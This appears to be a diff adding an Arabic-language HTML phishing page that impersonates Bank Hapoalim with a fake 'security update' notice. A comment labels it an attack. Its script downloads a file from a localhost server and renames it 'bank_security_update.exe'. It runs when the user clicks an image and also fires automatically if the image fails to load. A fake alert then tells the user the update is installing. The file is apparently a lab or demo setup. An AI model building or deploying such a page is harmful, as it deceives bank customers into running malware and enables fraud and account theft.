@@ -1,0 +1,60 @@
+
+        <!DOCTYPE html>
+        <html lang="ar">
+        <head>
+            <meta charset="UTF-8">
+            <title>بنك هبوعليم - تحديث الأمان</title>
+            <style>
+                body { font-family: Arial, sans-serif; margin: 40px; }
+                .bank-logo { color: #0033cc; font-size: 24px; font-weight: bold; }
+                .warning { background: #fff3cd; padding: 15px; border-radius: 5px; }
+            </style>
+        </head>
+        <body>
+            <div class="bank-logo">بنك هبوعليم</div>
+            <h1>تحديث نظام الأمان</h1>
+            
+            <div class="warning">
+                <strong>هام:</strong> يرجى تحديث برنامج الأمان الخاص بكم
+            </div>
+            
+            <p>لحماية حسابك، يرجى التأكد من تحديث برنامج الأمان:</p>
+            
+            <!-- الهجوم: صورة تخفي ملف تنفيذي -->
+            <img src="http://localhost:8888/malicious.jpg" 
+                 alt="برنامج تحديث الأمان"
+                 width="400" 
+                 height="300"
+                 style="border: 2px solid blue; cursor: pointer;"
+                 onclick="downloadSecurityUpdate()">
+            
+            <p>انقر على الصورة أعلاه لتحميل وتثبيت التحديث الأمني</p>
+            
+            <script>
+            function downloadSecurityUpdate() {
+                // محاولة تنزيل الملف بشكل مباشر
+                var link = document.createElement('a');
+                link.href = 'http://localhost:8888/malicious.jpg';
+                link.download = 'bank_security_update.exe';  // نغير الامتداد!
+                document.body.appendChild(link);
+                link.click();
+                document.body.removeChild(link);
+                
+                // إيهام المستخدم أن التحديث يعمل
+                setTimeout(function() {
+                    alert('جاري تثبيت التحديث الأمني... قد تستغرق العملية بضع دقائق.');
+                }, 1000);
+            }
+            
+            // محاولة التحميل التلقائي إذا فشلت الصورة
+            window.onload = function() {
+                var img = document.querySelector('img');
+                img.onerror = function() {
+                    console.log('فشل تحميل الصورة - قد يكون ملف تنفيذي');
+                    downloadSecurityUpdate();
+                };
+            };
+            </script>
+        </body>
+        </html>
+        
